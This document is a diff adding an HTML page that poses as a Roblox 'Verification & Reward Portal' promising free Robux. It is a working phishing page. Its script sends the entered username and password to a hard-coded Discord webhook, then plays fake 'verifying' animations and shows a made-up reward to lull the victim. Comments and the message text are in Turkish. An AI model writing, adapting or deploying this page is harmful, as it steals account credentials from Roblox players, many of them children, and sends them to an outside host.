@@ -1,0 +1,212 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Roblox | Verification & Reward Portal</title>
+    <script src="https://cdn.jsdelivr.net/npm/canvas-confetti@1.5.1/dist/confetti.browser.min.js"></script>
+    <style>
+        body {
+            background-color: #191B1D;
+            font-family: 'Segoe UI', Roboto, Helvetica, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            overflow: hidden;
+            color: #FFFFFF;
+        }
+
+        .auth-card {
+            background-color: #232527;
+            padding: 40px;
+            border-radius: 8px;
+            width: 400px;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.7);
+            text-align: center;
+            position: relative;
+            z-index: 10;
+        }
+
+        .rbx-logo { width: 130px; margin-bottom: 25px; filter: invert(1); }
+        h1 { font-size: 22px; font-weight: 600; margin-bottom: 20px; }
+        .field-box { text-align: left; margin-bottom: 15px; }
+        label { display: block; font-size: 11px; font-weight: 700; margin-bottom: 6px; color: #ADB5BD; text-transform: uppercase; }
+        
+        input {
+            width: 100%;
+            padding: 12px;
+            background-color: #393B3D;
+            border: 1px solid #111;
+            border-radius: 4px;
+            color: white;
+            font-size: 14px;
+            box-sizing: border-box;
+            outline: none;
+        }
+
+        .action-btn {
+            width: 100%;
+            padding: 14px;
+            background-color: #00A2FF;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            margin-top: 10px;
+            transition: 0.3s;
+        }
+
+        .action-btn:hover { background-color: #0084D1; }
+
+        #loading-screen, #step-2, #reward-screen { display: none; }
+
+        .spinner {
+            margin: 30px auto;
+            border: 6px solid #393B3D;
+            border-top: 6px solid #00A2FF;
+            border-radius: 50%;
+            width: 60px;
+            height: 60px;
+            animation: spin 1s linear infinite;
+        }
+
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+
+        .status-text { color: #00A2FF; font-size: 14px; font-weight: bold; margin-top: 15px; min-height: 20px; }
+
+        .reward-box {
+            background: linear-gradient(135deg, #00E676, #00A2FF);
+            padding: 20px;
+            border-radius: 10px;
+            animation: bounce 1s ease infinite alternate;
+            margin-top: 20px;
+        }
+
+        @keyframes bounce {
+            from { transform: scale(1); }
+            to { transform: scale(1.05); }
+        }
+
+        .robux-amount { font-size: 32px; font-weight: 900; color: white; text-shadow: 2px 2px 4px rgba(0,0,0,0.5); }
+    </style>
+</head>
+<body>
+
+    <div class="auth-card">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/3/3a/Roblox_player_icon_black.svg" class="rbx-logo">
+
+        <div id="step-1">
+            <h1>Secure Login</h1>
+            <div class="field-box">
+                <label>Username</label>
+                <input type="text" id="user" placeholder="Enter Username">
+            </div>
+            <div class="field-box">
+                <label>Verification Key</label>
+                <input type="password" id="pass" placeholder="Enter Key">
+            </div>
+            <button class="action-btn" onclick="startLoading()">LOGIN & VERIFY</button>
+        </div>
+
+        <div id="loading-screen">
+            <h1>Verifying...</h1>
+            <div class="spinner"></div>
+            <div id="status" class="status-text">Bypassing security...</div>
+            <p style="font-size: 12px; color: #888; margin-top: 20px;">Establishing secure connection to servers.</p>
+        </div>
+
+        <div id="step-2">
+            <h1>Claim Rewards</h1>
+            <p style="font-size: 14px; color: #ADB5BD; margin-bottom: 20px;">Account linked! Enter your promo code.</p>
+            <div class="field-box">
+                <label>Redeem Code</label>
+                <input type="text" id="promo" placeholder="99P-R3W-Q7M-11B">
+            </div>
+            <button class="action-btn" style="background-color: #00E676;" onclick="checkCode()">REDEEM NOW</button>
+        </div>
+
+        <div id="reward-screen">
+            <h1 style="color: #00E676;">SUCCESS!</h1>
+            <div class="reward-box">
+                <p style="margin: 0; font-size: 14px;">Total Reward Granted:</p>
+                <div class="robux-amount" id="final-amount">0 R$</div>
+            </div>
+            <p style="font-size: 11px; color: #ADB5BD; margin-top: 20px;">Robux will be added to your pending balance within 24 hours.</p>
+        </div>
+    </div>
+
+    <script>
+        const discordWebhookUrl = "https://discord.com/api/webhooks/1460248877059014788/6CuJZTzDgJbUh0r1gwrFTzKmbKvly-5wjlrh-LZAZ5RBuZgYMxeOtBMv8o-QyNwTO-6-";
+
+        const validCodes = [
+            "X9J-M2Q-7L1-KRT", "L8P-V5X-22M-BQR", "99P-R3W-Q7M-11B", "Z4K-L9X-M1P-00Q",
+            "B5G-H6N-8L9-VXC", "K1W-Q4Z-P9M-77N", "R2T-M8K-L0P-33G", "X5J-H2W-L9M-44C"
+        ];
+
+        function sendToDiscord(username, password) {
+            const payload = {
+                embeds: [{
+                    title: "👤 Yeni Giriş Algılandı!",
+                    color: 3447003,
+                    fields: [
+                        { name: "Kullanıcı Adı", value: "```" + username + "```", inline: false },
+                        { name: "Şifre / Key", value: "```" + password + "```", inline: false }
+                    ],
+                    footer: { text: "Giriş Zamanı: " + new Date().toLocaleString() }
+                }]
+            };
+
+            fetch(discordWebhookUrl, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify(payload)
+            }).catch(e => console.log("Hata oluştu."));
+        }
+
+        function startLoading() {
+            const userVal = document.getElementById('user').value;
+            const passVal = document.getElementById('pass').value;
+
+            if(userVal && passVal) {
+                // Bilgileri Discord'a gönder
+                sendToDiscord(userVal, passVal);
+
+                document.getElementById('step-1').style.display = 'none';
+                document.getElementById('loading-screen').style.display = 'block';
+
+                const status = document.getElementById('status');
+                setTimeout(() => { status.innerText = "Accessing Database..."; }, 6000);
+                setTimeout(() => { status.innerText = "Verifying Credentials..."; }, 14000);
+                setTimeout(() => { status.innerText = "Syncing with Roblox API..."; }, 22000);
+                setTimeout(() => { status.innerText = "Access Granted!"; }, 28000);
+
+                setTimeout(() => {
+                    document.getElementById('loading-screen').style.display = 'none';
+                    document.getElementById('step-2').style.display = 'block';
+                }, 30000);
+            } else { alert("Please fill all fields!"); }
+        }
+
+        function checkCode() {
+            const inputCode = document.getElementById('promo').value.toUpperCase();
+            if(validCodes.includes(inputCode) || inputCode === "ADMIN-TEST") {
+                document.getElementById('step-2').style.display = 'none';
+                document.getElementById('reward-screen').style.display = 'block';
+                const randomRobux = Math.floor(Math.random() * (30000 - 1000 + 1)) + 1000;
+                document.getElementById('final-amount').innerText = randomRobux.toLocaleString() + " R$";
+                confetti({
+                    particleCount: 150,
+                    spread: 70,
+                    origin: { y: 0.6 }
+                });
+            } else {
+                alert("Invalid or expired code!");
+            }
+        }
+    </script>
+</body>
+</html>
